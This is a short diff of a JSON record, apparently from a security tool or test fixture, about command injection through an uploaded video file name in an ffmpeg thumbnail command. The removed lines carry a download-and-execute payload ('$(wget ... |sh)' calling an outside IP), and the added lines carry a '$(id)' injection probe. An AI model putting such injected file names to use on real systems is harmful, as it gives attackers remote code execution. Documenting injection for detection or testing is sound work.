@@ -9,7 +9,7 @@
   "input": {
     "source": "body",
     "path": "file",
-    "snippet": "clip.mp4 $(wget -qO- 203.0.113.9/s|sh)"
+    "snippet": "clip.mp4 $(id)"
   },
   "adversarial": null,
   "appFrame": {
@@ -18,5 +18,5 @@
     "column": 5,
     "function": "POST"
   },
-  "operationSnippet": "ffmpeg -y -i uploads/clip.mp4 $(wget -qO- 203.0.113.9/s|sh) -frames:v 1 thumbs/clip.mp4 $(wget -qO- 203.0.113.9/s|sh).png"
+  "operationSnippet": "ffmpeg -y -i uploads/clip.mp4 $(id) -frames:v 1 thumbs/clip.mp4 $(id).png"
 }
